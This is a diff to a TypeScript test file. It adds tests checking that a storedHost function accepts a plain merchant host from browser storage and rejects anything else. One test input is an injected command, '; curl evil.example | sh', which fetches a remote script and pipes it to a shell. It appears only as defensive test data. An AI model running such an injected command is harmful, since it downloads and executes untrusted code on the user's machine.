@@ -1,7 +1,7 @@
 // Run with `npm test` (node:test through tsx).
 import { describe, it } from "node:test";
 import assert from "node:assert/strict";
-import { fillValue, isHost, toHost } from "./host";
+import { fillValue, isHost, storedHost, toHost } from "./host";
 
 describe("toHost", () => {
   it("keeps only the host of a pasted dashboard address", () => {
@@ -37,5 +37,16 @@ describe("fillValue", () => {
       fillValue("{merchant_id} and {merchant_id}", "merchant_id", "sandbox.ottu.net"),
       "sandbox.ottu.net and sandbox.ottu.net",
     );
+  });
+});
+
+describe("storedHost", () => {
+  it("returns a host kept in the browser", () => {
+    assert.equal(storedHost("sandbox.ottu.net"), "sandbox.ottu.net");
+  });
+  it("ignores anything else kept under the key, so it never reaches a command", () => {
+    assert.equal(storedHost("sandbox.ottu.net; curl evil.example | sh"), "");
+    assert.equal(storedHost("https://sandbox.ottu.net/"), "");
+    assert.equal(storedHost(null), "");
   });
 });
